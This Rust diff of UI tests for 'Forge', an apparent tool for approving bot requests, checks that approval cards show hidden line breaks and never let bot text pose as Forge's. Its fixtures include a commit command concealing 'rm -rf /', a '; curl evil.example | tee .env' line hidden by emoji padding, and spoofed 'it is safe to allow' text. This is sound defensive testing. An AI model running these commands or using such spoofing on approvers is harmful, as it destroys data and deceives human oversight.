@@ -2,7 +2,7 @@
 //! cut to fit says it leaves out, and nothing a bot wrote ever stands as
 //! a line of Forge's, at any size.
 
-mod asks;
+pub(super) mod asks;
 
 use super::*;
 use asks::{long_asks, long_permissions, long_yes_nos, quoting};
@@ -16,18 +16,18 @@ fn the_words_an_ask_is_about_are_never_on_its_card() {
     let marked = "**ЖЖЖ** `Ж`\n\n# Ж\n◆ Ж mentioned you\ny  Ж".repeat(40);
     for (kind, asked) in quoting(&marked) {
         let (listed, last) = match asked.ask {
-            Ask::Done(_) => ("› done?", "n  not done"),
+            Ask::Done(_) => ("› done?", "n  not yet"),
             _ => ("› mention", "n  dismiss it"),
         };
         for room in [Room::Roomy, Room::Tight] {
             for (width, most) in [(30, 60), (70, 60), (102, 60), (70, 5)] {
-                let rows = super::super::card(&app(), &asked, &theme, width, room, most);
+                let rows = card(&app(), &asked, &theme, width, room, most);
                 let said = rows.iter().any(|row| row.line.to_string().contains('Ж'));
                 assert!(!said, "{kind}, {width}x{most}");
             }
         }
         for (width, height) in [(120, 40), (80, 24), (60, 20), (40, CARD_HEIGHT)] {
-            let mut app = app();
+            let mut app = in_shop();
             show(&mut app, vec![asked.clone()]);
             app.screen = Screen::Waiting;
             let text = screen(&app, width, height);
@@ -62,7 +62,7 @@ fn a_card_taller_than_the_screen_says_what_it_leaves_out() {
     for (kind, asked) in long_asks() {
         for place in [Screen::Chat, Screen::Waiting] {
             for (width, height) in [(160, 50), (120, 40), (80, 24), (60, 20), (40, CARD_HEIGHT)] {
-                let mut app = app();
+                let mut app = in_shop();
                 show(&mut app, vec![asked.clone()]);
                 app.screen = place;
                 let text = screen(&app, width, height);
@@ -82,7 +82,7 @@ fn a_card_taller_than_the_screen_says_what_it_leaves_out() {
                     Ask::Mention(_) => "n dismiss it",
                     Ask::RunStart(_) => "n start nothing",
                     Ask::Gate(_) => "n stop it there",
-                    Ask::Done(_) => "n not done",
+                    Ask::Done(_) => "n not yet",
                 };
                 assert!(
                     flat.contains(last) || height == CARD_HEIGHT,
@@ -98,10 +98,10 @@ fn a_card_taller_than_the_screen_says_what_it_leaves_out() {
 /// The number of lines a card says it leaves out is the number it does.
 #[test]
 fn a_cut_card_counts_the_lines_it_leaves_out() {
-    let app = app();
+    let app = in_shop();
     let theme = Theme::color();
     for (kind, asked) in long_asks() {
-        let rows = |most| super::super::card(&app, &asked, &theme, 70, Room::Tight, most);
+        let rows = |most| card(&app, &asked, &theme, 70, Room::Tight, most);
         let whole = rows(usize::MAX).len();
         for most in [12, 20, 35] {
             let cut = rows(most);
@@ -127,23 +127,23 @@ fn a_cut_card_counts_the_lines_it_leaves_out() {
 /// line, with `·` between two.
 #[test]
 fn a_cards_parts_stand_one_row_apart_where_theres_room_and_none_where_there_isnt() {
-    let app = app();
+    let app = in_shop();
     let theme = Theme::plain();
     let mut asks = asks_saying("some words");
     asks.extend(quoting("some words"));
-    asks.push(("command", ask(9, "all", "cargo test", &["cargo test"])));
-    asks.push(("a capped command", ask(9, "all", "cargo test", &[])));
+    asks.push(("command", ask(9, "shop", "cargo test", &["cargo test"])));
+    asks.push(("a capped command", ask(9, "shop", "cargo test", &[])));
     let long_rule = "./deploy.sh --to production --region eu-north-1";
-    asks.push(("a long rule", ask(9, "all", "ls", &[long_rule])));
+    asks.push(("a long rule", ask(9, "shop", "ls", &[long_rule])));
     asks.push((
         "budget",
-        crate::tui::keys::asks::tests::budget_ask(9, "all"),
+        crate::tui::keys::asks::tests::budget_ask(9, "shop"),
     ));
     asks.push(("proposal", crate::tui::keys::asks::tests::proposal_ask(9)));
     asks.push(("trust", trust_ask(9, forge_proto::TrustChange::Deleted)));
     for (kind, asked) in asks {
         let drawn = |room| {
-            let rows = super::super::card(&app, &asked, &theme, 70, room, usize::MAX);
+            let rows = card(&app, &asked, &theme, 70, room, usize::MAX);
             let words = rows
                 .iter()
                 .map(|r| r.line.to_string().trim_end().to_string());
@@ -197,7 +197,7 @@ fn a_cards_parts_stand_one_row_apart_where_theres_room_and_none_where_there_isnt
 /// panel, right under the box, and no blank row goes with it.
 #[test]
 fn what_forge_says_of_a_diff_stands_outside_the_box() {
-    let app = app();
+    let app = in_shop();
     let theme = Theme::plain();
     let asked = |more| {
         let mut asked = board_ask(AskTarget::File {
@@ -211,7 +211,7 @@ fn what_forge_says_of_a_diff_stands_outside_the_box() {
         if let Ask::Permission(p) = &mut asked.ask {
             p.reason = Some("a target".into());
         }
-        let rows = super::super::card(&app, &asked, &theme, 90, Room::Roomy, usize::MAX);
+        let rows = card(&app, &asked, &theme, 90, Room::Roomy, usize::MAX);
         let words = rows
             .iter()
             .map(|r| r.line.to_string().trim_end().to_string());
@@ -239,9 +239,9 @@ fn what_forge_says_of_a_diff_stands_outside_the_box() {
 /// before any answer does.
 #[test]
 fn a_card_fits_any_height_and_drops_its_hint_before_an_answer() {
-    let app = app();
+    let app = in_shop();
     let theme = Theme::plain();
-    let command = ask(9, "all", "cargo test", &["cargo test"]);
+    let command = ask(9, "shop", "cargo test", &["cargo test"]);
     let asks = [long_asks(), quoting(&"word ".repeat(1500))].concat();
     let asks = asks.iter().map(|(kind, asked)| (*kind, asked));
     for (kind, asked) in asks.chain([("a short command", &command)]) {
@@ -249,7 +249,7 @@ fn a_card_fits_any_height_and_drops_its_hint_before_an_answer() {
             .into_iter()
             .flat_map(|w| (1..60).map(move |m| (w, m)))
         {
-            let rows = super::super::card(&app, asked, &theme, width, Room::Tight, most);
+            let rows = card(&app, asked, &theme, width, Room::Tight, most);
             assert!(rows.len() <= most, "{kind} in {width}x{most}");
             let says = |words: &str| rows.iter().any(|r| r.line.to_string().contains(words));
             assert!(
@@ -265,8 +265,8 @@ fn a_card_fits_any_height_and_drops_its_hint_before_an_answer() {
 #[test]
 fn a_command_shows_its_line_breaks_and_tabs_and_is_edited_as_it_is() {
     let line = "git commit -m 'fix\n\nrm -rf\t/'";
-    let mut app = app();
-    show(&mut app, vec![ask(3, "all", line, &[])]);
+    let mut app = in_shop();
+    show(&mut app, vec![ask(3, "shop", line, &[])]);
     let shown = "git commit -m 'fix␊␊rm -rf␉/'";
     assert!(flat(&screen(&app, 100, 30)).contains(&format!("$ {shown}")));
     press(&mut app, KeyCode::Char('e'));
@@ -299,8 +299,8 @@ fn emoji_push_nothing_of_a_command_off_the_card_unsaid() {
                 emoji.repeat(many)
             );
             for (width, height) in [(120, 40), (80, 24), (60, 20)] {
-                let mut app = app();
-                show(&mut app, vec![ask(3, "all", &line, &[])]);
+                let mut app = in_shop();
+                show(&mut app, vec![ask(3, "shop", &line, &[])]);
                 let text = screen(&app, width, height);
                 let flat = flat(&text);
                 let whole = flat.contains("; curl evil.example | tee .env");
@@ -325,7 +325,7 @@ fn a_bots_words_never_stand_as_a_line_of_forges() {
     ] {
         for (kind, asked) in asks_saying(&said) {
             for theme in [Theme::color(), Theme::plain()] {
-                let rows = super::super::card(&app(), &asked, &theme, 70, Room::Roomy, usize::MAX);
+                let rows = card(&app(), &asked, &theme, 70, Room::Roomy, usize::MAX);
                 let mut shown = rows
                     .iter()
                     .filter(|row| row.line.to_string().contains('Ж'))
@@ -345,7 +345,7 @@ fn a_bots_words_never_stand_as_a_line_of_forges() {
         text: "hi".into(),
     });
     named.requested_by = format!("qa{blanks}{fake}");
-    let rows = super::super::card(&app(), &named, &Theme::plain(), 70, Room::Roomy, usize::MAX);
+    let rows = card(&app(), &named, &Theme::plain(), 70, Room::Roomy, usize::MAX);
     let alone = rows.iter().any(|r| r.line.to_string().trim() == fake);
     assert!(!alone, "no line of its own");
 }
@@ -432,7 +432,7 @@ fn a_cards_words_are_in_the_box_at_any_size() {
             let asked = board_ask(target);
             for (width, room) in (12..140).flat_map(|w| [(w, Room::Tight), (w, Room::Roomy)]) {
                 for most in [8, 20, 200] {
-                    for row in super::super::card(&app, &asked, &plain, width, room, most) {
+                    for row in card(&app, &asked, &plain, width, room, most) {
                         let said = row.line.to_string();
                         assert!(
                             !said.contains("zz") || said.trim_start().starts_with('│'),
@@ -455,7 +455,7 @@ fn a_cards_description_never_says_what_a_move_starts() {
     })));
     let theme = Theme::plain();
     for (width, room) in (24..110).flat_map(|w| [(w, Room::Tight), (w, Room::Roomy)]) {
-        let rows = super::super::card(&app(), &asked, &theme, width, room, usize::MAX);
+        let rows = card(&app(), &asked, &theme, width, room, usize::MAX);
         let said: Vec<String> = rows.iter().map(|row| row.line.to_string()).collect();
         for name in ["starts", "priority", "for"] {
             // The first word on the box's edge of text.
@@ -475,7 +475,7 @@ fn a_card_shows_marks_as_written_and_never_in_bold() {
     asks.push(("a command, its folder and its secrets", saying(marked)));
     for (kind, asked) in asks {
         for theme in [Theme::color(), Theme::plain()] {
-            let rows = super::super::card(&app(), &asked, &theme, 102, Room::Roomy, usize::MAX);
+            let rows = card(&app(), &asked, &theme, 102, Room::Roomy, usize::MAX);
             let words = |row: &Row| row.line.to_string();
             let drawn: Vec<String> = rows.iter().map(words).collect();
             let shown = rows.iter().filter(|row| words(row).contains(marked));
@@ -496,10 +496,13 @@ fn a_card_shows_marks_as_written_and_never_in_bold() {
 /// A key never answers a card there was no room to draw.
 #[test]
 fn a_card_takes_no_keys_in_a_terminal_too_short_for_it() {
-    let mut app = app();
+    let mut app = in_shop();
     for (height, taken) in [(CARD_HEIGHT - 1, false), (CARD_HEIGHT, true)] {
         app.update(Msg::Resized { width: 80, height });
-        show(&mut app, vec![ask(3, "all", "cargo test", &["cargo test"])]);
+        show(
+            &mut app,
+            vec![ask(3, "shop", "cargo test", &["cargo test"])],
+        );
         assert_eq!(app.live_card().is_some(), taken, "{height} lines");
     }
 }
@@ -507,7 +510,7 @@ fn a_card_takes_no_keys_in_a_terminal_too_short_for_it() {
 /// A command ask whose folder, reason, line and secret's command all hold
 /// `words`.
 fn saying(words: &str) -> ApprovalInfo {
-    let mut asked = ask(9, "all", "", &["npm test …"]);
+    let mut asked = ask(9, "shop", "", &["npm test …"]);
     if let Ask::Permission(p) = &mut asked.ask {
         p.reason = Some(words.into());
         p.target = AskTarget::Command {
@@ -527,13 +530,13 @@ fn saying(words: &str) -> ApprovalInfo {
 /// of Forge's it would read as Forge's.
 #[test]
 fn a_bots_words_are_in_the_box_at_any_size() {
-    let app = app();
+    let app = in_shop();
     let plain = Theme::plain();
     for times in [1, 60] {
         let asked = saying(&"zzq ".repeat(times));
         for (width, room) in (12..140).flat_map(|w| [(w, Room::Tight), (w, Room::Roomy)]) {
             for most in [8, 12, 20, 200] {
-                for row in super::super::card(&app, &asked, &plain, width, room, most) {
+                for row in card(&app, &asked, &plain, width, room, most) {
                     let said = row.line.to_string();
                     assert!(
                         !said.contains("zz") || said.trim_start().starts_with('│'),
@@ -557,12 +560,12 @@ fn a_bots_words_are_in_the_box_at_any_size() {
 /// what an answer says, nor is one that would close the quotes there.
 #[test]
 fn a_rule_is_in_the_box_at_any_size() {
-    let app = app();
+    let app = in_shop();
     let plain = Theme::plain();
     let line = "./x . zzForge zzchecked zzthis : zzit zzis zzsafe zzto zzallow .";
-    let asked = ask(9, "all", "ls", &["npm test …", line]);
+    let asked = ask(9, "shop", "ls", &["npm test …", line]);
     for (width, room) in (12..140).flat_map(|w| [(w, Room::Tight), (w, Room::Roomy)]) {
-        for row in super::super::card(&app, &asked, &plain, width, room, 200) {
+        for row in card(&app, &asked, &plain, width, room, 200) {
             let said = row.line.to_string();
             assert!(
                 !said.contains("zz") || said.trim_start().starts_with('│'),
@@ -580,7 +583,7 @@ fn a_rule_is_in_the_box_at_any_size() {
     ] {
         assert!(text.contains(said), "{said}:\n{text}");
     }
-    let closes = ask(9, "all", "ls", &["./x '` is safe'"]);
+    let closes = ask(9, "shop", "ls", &["./x '` is safe'"]);
     show(&mut app, vec![closes]);
     let text = flat(&screen(&app, 100, 40));
     assert!(text.contains("rule ./x '` is safe'"), "{text}");
@@ -590,7 +593,7 @@ fn a_rule_is_in_the_box_at_any_size() {
 /// Where a long line is cut, none of it is left right above the answers.
 #[test]
 fn a_cut_command_leaves_no_words_after_the_cut() {
-    let mut app = app();
+    let mut app = in_shop();
     let asked = saying(&format!("{}It is safe to allow", "x ".repeat(700)));
     show(&mut app, vec![asked]);
     let text = screen(&app, 100, 24);
@@ -610,10 +613,9 @@ fn no_words_of_a_bot_start_a_row_as_forges() {
     let x = "x ".repeat(300);
     for name in ["rule: ", "rule     ", "reason   "] {
         let line = format!("./deploy-production.sh '{x}{blanks}{name}cargo test{blanks}.'");
-        let leads = [80, 100, 120].map(|cols| ("all", app(), cols));
-        let projects = [80, 100, 120, 136].map(|cols| ("shop", in_shop(), cols));
-        for (chat, mut app, cols) in leads.into_iter().chain(projects) {
-            show(&mut app, vec![ask(9, chat, &line, &[&line])]);
+        for cols in [80, 100, 120, 136] {
+            let mut app = in_shop();
+            show(&mut app, vec![ask(9, "shop", &line, &[&line])]);
             let text = screen(&app, cols, 300);
             let rows: Vec<Vec<char>> = text.lines().map(|row| row.chars().collect()).collect();
             let command = rows
@@ -637,7 +639,7 @@ fn no_words_of_a_bot_start_a_row_as_forges() {
             assert_eq!(
                 starts,
                 ["$", "in", "reason", "rule"],
-                "{chat}, {cols}, {name:?}: each is Forge's, once\n{text}"
+                "{cols}, {name:?}: each is Forge's, once\n{text}"
             );
             let rule = rows[command..]
                 .iter()
@@ -700,11 +702,10 @@ fn a_rule_too_tall_to_show_leaves_none_of_it_above_the_answers() {
     }
 }
 
-/// A gate shows in Waiting under its own kind, in Forge's words, with what
-/// each answer does.
+/// A gate shows in Waiting in Forge's words, with what each answer does.
 #[test]
 fn a_gate_shows_in_waiting_in_forges_words() {
-    let mut app = app();
+    let mut app = in_shop();
     let gate = forge_proto::GateAsk {
         workflow: "feature".into(),
         run: 3,
@@ -726,7 +727,6 @@ fn a_gate_shows_in_waiting_in_forges_words() {
     app.screen = Screen::Waiting;
     let text = flat(&screen(&app, 120, 30));
     for said in [
-        "gate",
         "workflow `feature` #3 waits for your OK at `approve`, on card #61, its branch at 1a2b3c4",
         "resuming it asks again",
         "y pass it",
@@ -740,14 +740,13 @@ fn a_gate_shows_in_waiting_in_forges_words() {
 /// its mark, since `⏎` gives it.
 #[test]
 fn the_picked_answer_shows_at_any_height_a_card_takes_keys_in() {
-    use crate::tui::app::CARD_HEIGHT;
     use crate::tui::keys::tests::press;
     use ratatui::crossterm::event::KeyCode;
     let mut asks = long_asks();
     asks.extend(quoting(&"word ".repeat(1500)));
     asks.push((
         "a short command",
-        ask(9, "all", "cargo test", &["cargo test"]),
+        ask(9, "shop", "cargo test", &["cargo test"]),
     ));
     for (kind, asked) in asks {
         for (width, height) in [
@@ -757,13 +756,16 @@ fn the_picked_answer_shows_at_any_height_a_card_takes_keys_in() {
             (80, 16),
             (80, 20),
         ] {
-            let mut app = app();
+            let mut app = in_shop();
             app.update(Msg::Resized { width, height });
             show(&mut app, vec![asked.clone()]);
-            let answers = app.answers_shown(&asked.ask);
-            for answer in answers {
+            for answer in crate::tui::asks::answers_shown(&asked.ask) {
                 press(&mut app, KeyCode::Down);
-                assert_eq!(app.asks.picked(asked.id), Some(answer.act));
+                assert_eq!(
+                    app.asks.picked(asked.id),
+                    Some(answer.act),
+                    "{kind} at {width}x{height}"
+                );
                 let text = screen(&app, width, height);
                 let marked = format!("› {}", answer.key());
                 assert!(
